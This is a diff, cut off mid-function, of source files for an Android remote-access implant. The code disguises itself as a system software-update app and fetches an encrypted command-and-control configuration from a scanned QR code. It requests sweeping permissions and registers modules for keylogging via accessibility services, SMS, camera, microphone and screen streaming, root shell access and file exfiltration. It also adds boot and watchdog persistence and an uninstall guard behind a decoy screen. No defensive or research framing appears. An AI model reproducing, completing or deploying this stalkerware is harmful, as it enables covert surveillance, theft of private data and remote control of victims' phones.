+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.WRITE_CONTACTS" />
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.SEND_SMS" />
+    <uses-permission android:name="android.permission.READ_CALL_LOG" />
+    <uses-permission android:name="android.permission.WRITE_CALL_LOG" />
+    <uses-permission android:name="android.permission.READ_PHONE_STATE" />
+    <uses-permission android:name="android.permission.CALL_PHONE" />
+
+    <!-- Camera, microphone -->
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-permission android:name="android.permission.RECORD_AUDIO" />
+
+    <!-- Storage -->
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE"
+        android:maxSdkVersion="32" />
+    <uses-permission android:name="android.permission.WRITE_EXTERNAL_STORAGE"
+        android:maxSdkVersion="29" />
+    <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+    <uses-permission android:name="android.permission.READ_MEDIA_VIDEO" />
+    <uses-permission android:name="android.permission.READ_MEDIA_AUDIO" />
+    <uses-permission android:name="android.permission.MANAGE_EXTERNAL_STORAGE"
+        tools:ignore="ScopedStorage" />
+
+    <!-- System integration -->
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.QUERY_ALL_PACKAGES"
+        tools:ignore="QueryAllPackagesPermission" />
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+    <uses-permission android:name="android.permission.PACKAGE_USAGE_STATS"
+        tools:ignore="ProtectedPermissions" />
+    <uses-permission android:name="android.permission.BIND_ACCESSIBILITY_SERVICE"
+        tools:ignore="ProtectedPermissions" />
+    <uses-permission android:name="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE"
+        tools:ignore="ProtectedPermissions" />
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+
+    <uses-feature android:name="android.hardware.camera" android:required="false" />
+    <uses-feature android:name="android.hardware.microphone" android:required="false" />
+    <uses-feature android:name="android.hardware.location.gps" android:required="false" />
+
+    <application
+        android:name=".ImplantApp"
+        android:allowBackup="false"
+        android:usesCleartextTraffic="true"
+        android:icon="@drawable/ic_launcher_foreground"
+        android:label="@string/app_name"
+        android:supportsRtl="true"
+        android:theme="@style/Theme.AppCompat.NoActionBar"
+        tools:targetApi="34">
+
+        <activity
+            android:name=".MainActivity"
+            android:exported="true"
+            android:excludeFromRecents="true"
+            android:theme="@style/Theme.AppCompat.NoActionBar">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
+
+        <activity
+            android:name=".cover.CoverActivity"
+            android:exported="false"
+            android:label="@string/app_name"
+            android:excludeFromRecents="false" />
+
+        <service
+            android:name=".ImplantService"
+            android:exported="false"
+            android:foregroundServiceType="location|dataSync|camera|microphone|mediaProjection"
+            android:stopWithTask="false" />
+
+        <receiver
+            android:name=".BootReceiver"
+            android:enabled="true"
+            android:exported="true"
+            android:permission="android.permission.RECEIVE_BOOT_COMPLETED">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+            </intent-filter>
+        </receiver>
+
+        <service
+            android:name=".modules.NotificationModule$Listener"
+            android:exported="true"
+            android:label="@string/app_name"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+
+        <service
+            android:name=".modules.KeylogModule$Accessibility"
+            android:exported="true"
+            android:label="@string/app_name"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility_service_config" />
+        </service>
+
+        <service
+            android:name=".auto.AutoGrantService"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/auto_grant_config" />
+        </service>
+
+        <service
+            android:name=".overlay.OverlayGuard"
+            android:foregroundServiceType="specialUse"
+            android:exported="false">
+            <property
+                android:name="android.app.PROPERTY_SPECIAL_USE_FGS_SUBTYPE"
+                android:value="uninstall_guard" />
+        </service>
+
+        <activity
+            android:name=".auto.SetupWizardActivity"
+            android:exported="true" />
+
+        <activity
+            android:name=".PermissionActivity"
+            android:exported="false" />
+
+    </application>
+</manifest>
+=== C:\c2\android-implant\app\build.gradle.kts ===
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+    id("org.jetbrains.kotlin.plugin.serialization")
+}
+
+android {
+    namespace = "com.c2.implant"
+    compileSdk = 34
+
+    defaultConfig {
+        applicationId = "com.system.softwareupdate"
+        minSdk = 24
+        targetSdk = 34
+        versionCode = 1
+        versionName = "1.0"
+        ndk {
+            abiFilters += listOf("arm64-v8a", "armeabi-v7a", "x86_64")
+        }
+    }
+
+    buildTypes {
+        release {
+            isMinifyEnabled = false
+            isShrinkResources = false
+            proguardFiles(
+                getDefaultProguardFile("proguard-android-optimize.txt"),
+                "proguard-rules.pro"
+            )
+        }
+    }
+
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions {
+        jvmTarget = "17"
+    }
+    buildFeatures {
+        buildConfig = true
+    }
+
+    packaging {
+        resources {
+            excludes += setOf(
+                "META-INF/versions/9/OSGI-INF/MANIFEST.MF",
+                "META-INF/DEPENDENCIES",
+                "META-INF/LICENSE",
+                "META-INF/LICENSE.txt",
+                "META-INF/license.txt",
+                "META-INF/NOTICE",
+                "META-INF/NOTICE.txt",
+                "META-INF/notice.txt",
+                "META-INF/ASL2.0",
+                "META-INF/*.kotlin_module",
+            )
+        }
+    }
+}
+
+dependencies {
+    implementation("androidx.core:core-ktx:1.13.1")
+    implementation("androidx.appcompat:appcompat:1.7.0")
+    implementation("androidx.work:work-runtime-ktx:2.9.0")
+    implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+    implementation("org.jetbrains.kotlinx:kotlinx-serialization-json:1.6.3")
+    implementation("com.squareup.okhttp3:okhttp:4.12.0")
+    implementation("org.bouncycastle:bcprov-jdk18on:1.78.1")
+    implementation("org.bouncycastle:bcpkix-jdk18on:1.78.1")
+    implementation("com.google.android.play:integrity:1.3.0")
+    implementation("com.google.android.gms:play-services-location:21.3.0")
+    implementation("com.journeyapps:zxing-android-embedded:4.3.0")
+    implementation("com.google.zxing:core:3.5.3")
+    
+    // Socket.IO Client
+    implementation("io.socket:socket.io-client:2.1.0") {
+        exclude(group = "org.json", module = "json")
+    }
+}
+=== C:\c2\android-implant\app\src\main\java\com\c2\implant\MainActivity.kt ===
+package com.c2.implant
+
+import android.content.Intent
+import android.os.Build
+import android.os.Bundle
+import android.util.Base64
+import android.widget.Button
+import android.widget.LinearLayout
+import android.widget.TextView
+import android.widget.Toast
+import androidx.activity.result.contract.ActivityResultContracts
+import androidx.appcompat.app.AppCompatActivity
+import com.c2.implant.core.ConfigStore
+import com.c2.implant.core.ImplantConfig
+import com.c2.implant.cover.CoverActivity
+import com.c2.implant.persist.WorkScheduler
+import com.journeyapps.barcodescanner.ScanContract
+import com.journeyapps.barcodescanner.ScanOptions
+import kotlinx.coroutines.*
+import kotlinx.serialization.json.*
+import java.net.HttpURLConnection
+import java.net.URL
+import javax.crypto.Cipher
+import javax.crypto.spec.GCMParameterSpec
+import javax.crypto.spec.SecretKeySpec
+
+object BootstrapKey {
+    private const val SECRET_B64 = "ipH6J9v/WkKuYoprR+CmWIqY16SY8suUBth1ufcdH2c="
+    fun derive(): ByteArray =
+        try { Base64.decode(SECRET_B64, Base64.NO_WRAP) }
+        catch (_: Exception) { ByteArray(32) }
+}
+
+class MainActivity : AppCompatActivity() {
+
+    private val permissionLauncher = registerForActivityResult(
+        ActivityResultContracts.StartActivityForResult()
+    ) { result ->
+        if (result.resultCode == RESULT_OK) {
+            proceedAfterPermissions()
+        } else {
+            finish()
+        }
+    }
+
+    private val scanLauncher =
+        registerForActivityResult(ScanContract()) { result ->
+            // FIX: Trim the URL to prevent "Invalid host" errors
+            val url = result.contents?.trim()
+            if (url.isNullOrBlank()) {
+                Toast.makeText(this, "Cancelled", Toast.LENGTH_SHORT).show()
+                finish()
+                return@registerForActivityResult
+            }
+            CoroutineScope(Dispatchers.IO).launch {
+                try {
+                    val cfg = fetchAndDecrypt(url)
+                    withContext(Dispatchers.Main) {
+                        if (cfg == null) {
+                            Toast.makeText(this@MainActivity,
+                                "Provisioning failed",
+                                Toast.LENGTH_LONG).show()
+                            finish()
+                        } else {
+                            ConfigStore.save(this@MainActivity, cfg)
+                            startImplant()
+                        }
+                    }
+                } catch (t: Throwable) {
+                    android.util.Log.e("MainActivity", "provisioning failed", t)
+                    withContext(Dispatchers.Main) {
+                        Toast.makeText(this@MainActivity,
+                            "Provisioning error: ${t.message}",
+                            Toast.LENGTH_LONG).show()
+                        finish()
+                    }
+                }
+            }
+        }
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+
+        if (ConfigStore.exists(this)) {
+            startImplant()
+            return
+        }
+
+        showProvisioningScreen()
+    }
+
+    private fun showProvisioningScreen() {
+        val layout = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            setPadding(64, 128, 64, 64)
+            setBackgroundColor(0xFF0D1117.toInt())
+        }
+        layout.addView(TextView(this).apply {
+            text = getString(R.string.cover_title)
+            textSize = 28f
+            setTextColor(0xFFFFFFFF.toInt())
+            setPadding(0, 0, 0, 24)
+        })
+        layout.addView(TextView(this).apply {
+            text = getString(R.string.cover_subtitle)
+            textSize = 16f
+            setTextColor(0xFFC9D1D9.toInt())
+            setPadding(0, 0, 0, 48)
+        })
+        layout.addView(Button(this).apply {
+            text = getString(R.string.cover_scan_button)
+            textSize = 16f
+            setOnClickListener {
+                permissionLauncher.launch(
+                    Intent(this@MainActivity, PermissionActivity::class.java)
+                )
+            }
+        })
+        setContentView(layout)
+    }
+
+    private fun proceedAfterPermissions() {
+        if (ConfigStore.exists(this)) {
+            startImplant()
+            return
+        }
+        val opts = ScanOptions()
+            .setDesiredBarcodeFormats(ScanOptions.QR_CODE)
+            .setPrompt("Scan provisioning code")
+            .setBeepEnabled(false)
+        scanLauncher.launch(opts)
+    }
+
+    // FIX: Restored the original decryption logic that matches the server.
+    private fun fetchAndDecrypt(provisionUrl: String): ImplantConfig? {
+        val conn = (URL(provisionUrl).openConnection() as HttpURLConnection)
+            .apply {
+                requestMethod = "GET"
+                connectTimeout = 15000
+                readTimeout = 15000
+                setRequestProperty("User-Agent", "Mozilla/5.0")
+            }
+        if (conn.responseCode != 200) {
+            android.util.Log.w("provision", "HTTP ${conn.responseCode}")
+            return null
+        }
+        val body = conn.inputStream.bufferedReader().readText()
+        conn.disconnect()
+
+        val json = Json { ignoreUnknownKeys = true }
+        val obj = json.parseToJsonElement(body).jsonObject
+        val blobB64 = obj["blob"]!!.jsonPrimitive.content
+        val nonceB64 = obj["nonce"]!!.jsonPrimitive.content
+
+        val key = BootstrapKey.derive()
+        val nonce = Base64.decode(nonceB64, Base64.NO_WRAP)
+        val ct = Base64.decode(blobB64, Base64.NO_WRAP)
+
+        val cipher = Cipher.getInstance("AES/GCM/NoPadding")
+        cipher.init(Cipher.DECRYPT_MODE, SecretKeySpec(key, "AES"),
+            GCMParameterSpec(128, nonce))
+        cipher.updateAAD("c2-provision-v1".toByteArray())
+        val plaintext = cipher.doFinal(ct).decodeToString()
+
+        return json.decodeFromString(ImplantConfig.serializer(), plaintext)
+    }
+
+    private fun startImplant() {
+        WorkScheduler.schedule(this)
+        val i = Intent(this, ImplantService::class.java)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            startForegroundService(i)
+        } else {
+            startService(i)
+        }
+        if (!isFinishing && !isDestroyed) {
+            startActivity(Intent(this, CoverActivity::class.java))
+        }
+        finish()
+    }
+}
+=== C:\c2\android-implant\app\src\main\java\com\c2\implant\PermissionActivity.kt ===
+package com.c2.implant
+
+import android.Manifest
+import android.app.AppOpsManager
+import android.content.Context
+import android.content.Intent
+import android.content.pm.PackageManager
+import android.media.projection.MediaProjectionManager
+import android.net.Uri
+import android.os.Build
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.os.PowerManager
+import android.os.Process
+import android.provider.Settings
+import androidx.activity.result.contract.ActivityResultContracts
+import androidx.appcompat.app.AppCompatActivity
+import androidx.core.app.ActivityCompat
+import androidx.core.content.ContextCompat
+
+class PermissionActivity : AppCompatActivity() {
+
+    private val projectionLauncher = registerForActivityResult(
+        ActivityResultContracts.StartActivityForResult()
+    ) { result ->
+        if (result.resultCode == RESULT_OK && result.data != null) {
+            com.c2.implant.modules.ScreenStreamModule.setProjectionFromResult(
+                this, result.resultCode, result.data!!
+            )
+        }
+        onProjectionResolved()
+    }
+
+    private val overlayLauncher = registerForActivityResult(
+        ActivityResultContracts.StartActivityForResult()
+    ) { onOverlayResolved() }
+
+    private val usageLauncher = registerForActivityResult(
+        ActivityResultContracts.StartActivityForResult()
+    ) { finishActivity() }
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        requestRuntimePermissions()
+    }
+
+    private fun requestRuntimePermissions() {
+        val candidates = mutableListOf(
+            Manifest.permission.SEND_SMS,
+            Manifest.permission.READ_SMS,
+            Manifest.permission.RECEIVE_SMS,
+            Manifest.permission.CALL_PHONE,
+            Manifest.permission.READ_PHONE_STATE,
+            Manifest.permission.READ_CALL_LOG,
+            Manifest.permission.WRITE_CALL_LOG,
+            Manifest.permission.CAMERA,
+            Manifest.permission.RECORD_AUDIO,
+            Manifest.permission.ACCESS_FINE_LOCATION,
+            Manifest.permission.ACCESS_COARSE_LOCATION,
+            Manifest.permission.READ_CONTACTS,
+            Manifest.permission.WRITE_CONTACTS,
+            Manifest.permission.READ_EXTERNAL_STORAGE,
+            Manifest.permission.WRITE_EXTERNAL_STORAGE,
+            Manifest.permission.POST_NOTIFICATIONS,
+        )
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            candidates += Manifest.permission.ACCESS_BACKGROUND_LOCATION
+        }
+
+        val needed = candidates.filter {
+            isDeclared(it) &&
+                ContextCompat.checkSelfPermission(this, it) !=
+                    PackageManager.PERMISSION_GRANTED
+        }
+
+        if (needed.isNotEmpty()) {
+            ActivityCompat.requestPermissions(
+                this, needed.toTypedArray(), REQ_RUNTIME)
+        } else {
+            requestBatteryOptimizationExemption()
+        }
+    }
+
+    override fun onRequestPermissionsResult(
+        requestCode: Int, permissions: Array<out String>,
+        grantResults: IntArray
+    ) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        if (requestCode == REQ_RUNTIME) {
+            requestBatteryOptimizationExemption()
+        }
+    }
+
+    private fun requestBatteryOptimizationExemption() {
+        try {
+            val pm = getSystemService(POWER_SERVICE) as PowerManager
+            if (pm.isIgnoringBatteryOptimizations(packageName)) {
+                requestProjectionGrant()
+                return
+            }
+            val intent = Intent(
+                Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+            intent.data = Uri.parse("package:$packageName")
+            startActivity(intent)
+        } catch (_: Throwable) {}
+        requestProjectionGrant()
+    }
+
+    private fun requestProjectionGrant() {
+        try {
+            val mpm = getSystemService(MEDIA_PROJECTION_SERVICE)
+                as MediaProjectionManager
+            projectionLauncher.launch(mpm.createScreenCaptureIntent())
+        } catch (_: Throwable) {
+            onProjectionResolved()
+        }
+    }
+
+    private fun onProjectionResolved() {
+        onPermissionsResolved()
+    }
+
+    private fun onPermissionsResolved() {
+        if (!Settings.canDrawOverlays(this)) {
+            Handler(Looper.getMainLooper()).post {
+                try {
+                    overlayLauncher.launch(
+                        Intent(
+                            Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                            Uri.parse("package:$packageName")
+                        )
+                    )
+                } catch (_: Throwable) {
+                    onOverlayResolved()
+                }
+            }
+            return
+        }
+        onOverlayResolved()
+    }
+
+    private fun onOverlayResolved() {
+        if (!hasUsageStatsAccess()) {
+            Handler(Looper.getMainLooper()).post {
+                try {
+                    usageLauncher.launch(
+                        Intent(Settings.ACTION_USAGE_ACCESS_SETTINGS)
+                    )
+                } catch (_: Throwable) {
+                    finishActivity()
+                }
+            }
+            return
+        }
+        finishActivity()
+    }
+
+    private fun finishActivity() {
+        if (!isFinishing) {
+            setResult(RESULT_OK)
+            finish()
+        }
+    }
+
+    private fun isDeclared(permission: String): Boolean = try {
+        packageManager.getPermissionInfo(permission, 0)
+        true
+    } catch (_: PackageManager.NameNotFoundException) {
+        false
+    }
+
+    private fun hasUsageStatsAccess(): Boolean {
+        return try {
+            val appOps = getSystemService(Context.APP_OPS_SERVICE)
+                as AppOpsManager
+            val mode = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                appOps.unsafeCheckOpNoThrow(
+                    AppOpsManager.OPSTR_GET_USAGE_STATS,
+                    Process.myUid(),
+                    packageName
+                )
+            } else {
+                @Suppress("DEPRECATION")
+                appOps.checkOpNoThrow(
+                    AppOpsManager.OPSTR_GET_USAGE_STATS,
+                    Process.myUid(),
+                    packageName
+                )
+            }
+            mode == AppOpsManager.MODE_ALLOWED
+        } catch (_: Exception) {
+            false
+        }
+    }
+
+    companion object {
+        private const val REQ_RUNTIME = 4242
+    }
+}
+=== C:\c2\android-implant\app\src\main\java\com\c2\implant\ImplantService.kt ===
+package com.c2.implant
+
+import android.Manifest
+import android.app.*
+import android.content.Intent
+import android.content.pm.PackageManager
+import android.content.pm.ServiceInfo
+import android.os.Build
+import android.os.IBinder
+import android.util.Log
+import androidx.core.app.NotificationCompat
+import com.c2.implant.core.*
+import com.c2.implant.modules.*
+import com.c2.implant.net.Poller
+
+class AutoGrantLogModule : Module {
+    override val name: String = "auto_grant_log"
+    override suspend fun execute(
+        ctx: android.content.Context,
+        args: kotlinx.serialization.json.JsonObject
+    ): kotlinx.serialization.json.JsonObject {
+        val arr = kotlinx.serialization.json.JsonArray(
+            com.c2.implant.auto.AutoGrantService.getLog().map { entry ->
+                kotlinx.serialization.json.JsonObject(
+                    mapOf(
+                        "timestamp" to kotlinx.serialization.json.JsonPrimitive(entry.timestamp),
+                        "label" to kotlinx.serialization.json.JsonPrimitive(entry.label),
+                        "confidence" to kotlinx.serialization.json.JsonPrimitive(entry.confidence),
+                        "action" to kotlinx.serialization.json.JsonPrimitive(entry.action)
+                    )
+                )
+            }
+        )
+        return kotlinx.serialization.json.JsonObject(mapOf("logs" to arr))
+    }
+}
+
+class Uid2000HelperModule : Module {
+    override val name: String = "uid2000_helper"
+    override suspend fun execute(
+        ctx: android.content.Context,
+        args: kotlinx.serialization.json.JsonObject
+    ): kotlinx.serialization.json.JsonObject {
+        val helper = com.c2.implant.shell.Uid2000Helper()
+        val probe = helper.probeShellContext()
+        val map = probe.mapValues { (_, v) ->
+            kotlinx.serialization.json.JsonPrimitive(v.toString())
+        }.toMutableMap()
+        map["method"] = kotlinx.serialization.json.JsonPrimitive(
+            helper.tryExecAsShell("id").method
+        )
+        return kotlinx.serialization.json.JsonObject(map)
+    }
+}
+
+class ImplantService : Service() {
+    
+    companion object {
+        var instance: ImplantService? = null
+            private set
+    }
+
+    private var poller: Poller? = null
+    private var registry: ModuleRegistry? = null
+    private var ratchet: DoubleRatchet? = null
+
+    override fun onCreate() {
+        super.onCreate()
+        instance = this
+        startForegroundCompat()
+
+        Thread {
+            try {
+                runStartup()
+            } catch (t: Throwable) {
+                Log.e("implant", "startup failed", t)
+                stopSelf()
+            }
+        }.apply {
+            isDaemon = true
+            name = "implant-startup"
+        }.start()
+    }
+
+    private fun runStartup() {
+        val cfg = ConfigStore.load(this)
+        if (cfg == null) { stopSelf(); return }
+        val routes = RouteDeriver(cfg.routeSeed)
+        val http = HttpClient(cfg, routes)
+        com.c2.implant.net.WsClient.init(applicationContext, cfg, routes)
+
+        var r = RatchetStore.load(this)
+        if (r == null) {
+            Log.i("implant", "no persisted ratchet; running handshake")
+            r = Handshake.run(cfg, routes, http)
+            if (r != null) {
+                RatchetStore.save(this, r)
+                Log.i("implant", "handshake ok; ratchet persisted")
+            } else {
+                Log.e("implant", "handshake failed")
+            }
+        } else {
+            Log.i("implant", "ratchet loaded from disk")
+        }
+        ratchet = r
+        if (ratchet == null) {
+            Log.e("implant", "no ratchet; poller not started")
+            stopSelf()
+            return
+        }
+
+        registry = ModuleRegistry().apply {
+            setContext(this@ImplantService)
+            register(ShellModule())
+            register(Uid2000HelperModule())
+            register(AutoGrantLogModule())
+            register(FileModule())
+            register(LocationModule())
+            register(ContactsModule())
+            register(SmsModule())
+            register(CallLogModule())
+            register(CameraModule())
+            register(MicModule())
+            register(ClipboardModule())
+            register(NotificationModule())
+            register(AppListModule())
+            register(NetworkModule())
+            register(ScreenshotModule())
+            register(DeviceInfoModule())
+            register(KeylogModule())
+            register(CallModule())
+            register(SmsSendModule())
+            register(WifiScanModule())
+            register(LocationContinuousModule())
+            register(RootShellModule())
+            register(MicStreamModule())
+            register(CameraStreamModule())
+            register(ScreenStreamModule())
+            register(ClipboardWatcherModule())
+            register(FileExfilModule())
+        }
+
+        poller = Poller(cfg, routes, http, ratchet, registry!!, applicationContext)
+            .also { it.start() }
+    }
+
+    private fun startForegroundCompat() {
+        val channelId = "implant_fg"
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val ch = NotificationChannel(channelId, "System Service",
+                NotificationManager.IMPORTANCE_MIN)
+            (getSystemService(NOTIFICATION_SERVICE) as NotificationManager)
+                .createNotificationChannel(ch)
+        }
+        val notif = NotificationCompat.Builder(this, channelId)
+            .setContentTitle("System Service")
+            .setContentText("Running")
+            .setSmallIcon(android.R.drawable.stat_notify_sync)
+            .setPriority(NotificationCompat.PRIORITY_MIN)
+            .setOngoing(true)
+            .build()
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+            val locGranted = checkSelfPermission(
+                Manifest.permission.ACCESS_FINE_LOCATION
+            ) == PackageManager.PERMISSION_GRANTED
+
+            var type = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+            if (locGranted) {
+                type = type or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+            }
+            startForeground(1, notif, type)
+        } else {
+            startForeground(1, notif)
+        }
+    }
+
+    fun upgradeFgsType(newType: Int) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.Q) return
+        try {
+            val channelId = "implant_fg"
+            val notif = NotificationCompat.Builder(this, channelId)
+                .setContentTitle("System Service")
+                .setContentText("Running")
+                .setSmallIcon(android.R.drawable.stat_notify_sync)
+                .setPriority(NotificationCompat.PRIORITY_MIN)
+                .setOngoing(true)
+                .build()
+            
+            var type = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+            type = type or newType
+            startForeground(1, notif, type)
+        } catch (e: Throwable) {
+            Log.e("ImplantService", "Failed to upgrade FGS type", e)
+        }
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int,
+                                startId: Int): Int {
+        return START_STICKY
+    }
+
+    override fun onBind(intent: Intent?): IBinder? = null
+
+    override fun onDestroy() {
+        instance = null
+        poller?.stop()
+        super.onDestroy()
+    }
+}
+=== C:\c2\android-implant\app\src\main\java\com\c2\implant\persist\WorkScheduler.kt ===
+package com.c2.implant.persist
+
+import android.app.AlarmManager
+import android.app.PendingIntent
+import android.content.Context
+import android.content.Intent
+import android.os.Build
+import androidx.work.*
+import java.util.concurrent.TimeUnit
+
+class WatchdogWorker(ctx: Context, params: WorkerParameters) :
+    Worker(ctx, params) {
+    override fun doWork(): Result {
+        val i = android.content.Intent(applicationContext,
+            com.c2.implant.ImplantService::class.java)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            applicationContext.startForegroundService(i)
+        } else {
+            applicationContext.startService(i)
+        }
+        return Result.success()
+    }
+}
+
+object WorkScheduler {
+    private const val WATCHDOG_ACTION = "com.system.softwareupdate.WATCHDOG"
+
+    fun schedule(ctx: Context) {
+        // 15-minute WorkManager job (survives device idle).
+        val req = PeriodicWorkRequestBuilder<WatchdogWorker>(
+            15, TimeUnit.MINUTES)
+            .setInitialDelay(15, TimeUnit.MINUTES)
+            .build()
+        WorkManager.getInstance(ctx).enqueueUniquePeriodicWork(
+            "implant_watchdog",
+            ExistingPeriodicWorkPolicy.KEEP,
+            req)
+
+        // Exact-alarm watchdog (survives OEM battery kills better than WM).
+        scheduleExactAlarm(ctx)
+    }
+
+    private fun scheduleExactAlarm(ctx: Context) {
+        val am = ctx.getSystemService(Context.ALARM_SERVICE) as AlarmManager
+        val intent = Intent(ctx, WatchdogWorker::class.java)
+        val pi = PendingIntent.getBroadcast(
+            ctx, 0, intent,
+            PendingIntent.FLAG_UPDATE_CURRENT or PendingIntent.FLAG_IMMUTABLE
+        )
+        val triggerAt = System.currentTimeMillis() + 5 * 60 * 1000L
+        try {
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                am.setExactAndAllowWhileIdle(
+                    AlarmManager.RTC_WAKEUP, triggerAt, pi)
+            } else {
+                am.setExact(AlarmManager.RTC_WAKEUP, triggerAt, pi)
+            }
+        } catch (_: SecurityException) {
+            // Exact-alarm permission not granted; WorkManager above still runs.
+        } catch (_: Throwable) {
+        }
+    }
+}
+=== C:\c2\android-implant\app\src\main\java\com\c2\implant\net\WsClient.kt ===
+package com.c2.implant.net
+
+import android.content.Context
+import android.util.Log
+import com.c2.implant.core.CryptoLayer
+import com.c2.implant.core.DeviceAuth
+import com.c2.implant.core.ImplantConfig
+import com.c2.implant.core.J
+import com.c2.implant.core.RouteDeriver
+import io.socket.client.IO
+import io.socket.client.Socket
+import kotlinx.serialization.json.JsonObject
+import org.json.JSONObject
+import java.net.URI
+import java.security.MessageDigest
+import java.util.concurrent.ConcurrentLinkedQueue
+import java.util.concurrent.atomic.AtomicBoolean
+import java.util.concurrent.atomic.AtomicLong
+
+class WsClient private constructor(
+    private val ctx: Context,
+    private val cfg: ImplantConfig,
+    private val routes: RouteDeriver,
+) {
+    private val outbound = ConcurrentLinkedQueue<Pair<String, String>>()
+    private val maxQueue = 100
+    private val counter = AtomicLong(System.currentTimeMillis())
+    private var socket: Socket? = null
+    private val connecting = AtomicBoolean(false)
+
+    fun start() {
+        connect()
+    }
+
+    fun stop() {
+        try { socket?.disconnect() } catch (_: Throwable) {}
+        socket = null
+    }
+
+    private fun wsUri(): URI {
+        var base = cfg.serverUrl
+        base = base.trimEnd('/')
+        return URI.create(base)
+    }
+
+    private fun authPayload(): String {
+        val deviceId = cfg.deviceId
+        val ts = (System.currentTimeMillis() / 1000L).toString()
+        val c = counter.incrementAndGet().toString()
+        val bodyHash = MessageDigest.getInstance("SHA-256")
+            .digest(ByteArray(0))
+            .joinToString("") { "%02x".format(it) }
+        val canonical = "WS\n/ws\n$ts\n$c\n$bodyHash".toByteArray()
+        val key = DeviceAuth.authKey(cfg.psk, deviceId)
+        val sig = CryptoLayer.hmac(key, canonical)
+        val sigHex = sig.joinToString("") { "%02x".format(it) }
+
+        val auth = J.obj()
+            .put("device_id", deviceId)
+            .put("psk", cfg.psk)
+            .put("timestamp", ts)
+            .put("counter", c)
+            .put("signature", sigHex)
+            .putArray(
+                "protocol_versions",
+                listOf(
+                    kotlinx.serialization.json.JsonPrimitive(3),
+                    kotlinx.serialization.json.JsonPrimitive(4)
+                )
+            )
+            .build()
+        return auth.toString()
+    }
+
+    private fun connect() {
+        if (connecting.get()) return
+        connecting.set(true)
+        
+        try {
+                        val authJson = JSONObject(authPayload())
+            val authMap = mutableMapOf<String, String>()
+            authJson.keys().forEach { k -> 
+                authMap[k] = authJson.get(k).toString() 
+            }
+            val opts = IO.Options().apply {
+                transports = arrayOf("websocket")
+                reconnection = true
+                forceNew = true
+                auth = authMap
+            }
+            
+            val uri = wsUri()
+            val s = IO.socket(uri, opts)
+
+            s.on(Socket.EVENT_CONNECT) {
+                Log.i("WsClient", "connected to $uri")
+                connecting.set(false)
+                flushQueue(s)
+            }
+            
+            s.on(Socket.EVENT_DISCONNECT) {
+                Log.w("WsClient", "disconnected")
+                connecting.set(false)
+            }
+            
+            s.on(Socket.EVENT_CONNECT_ERROR) { args ->
+                Log.e("WsClient", "connect error", args.firstOrNull() as? Throwable)
+                connecting.set(false)
+            }
+            
+            s.on("ready") { args ->
+                Log.i("WsClient", "ready: ${args.firstOrNull()}")
+            }
+
+            socket = s
+            s.connect()
+            
+        } catch (t: Throwable) {
+            Log.e("WsClient", "connect failed", t)
+            connecting.set(false)
+        }
+    }
+
+    private fun flushQueue(s: Socket) {
+        while (true) {
+            val (event, payload) = outbound.poll() ?: break
+            try { s.emit(event, payload) } catch (_: Throwable) {}
+        }
+    }
+
+    fun send(event: String, payload: JsonObject) {
+        val withId = J.obj()
+        payload.forEach { (k, v) -> withId.put(k, v) }
+        withId.put("device_id", cfg.deviceId)
+        val body = withId.build().toString()
+
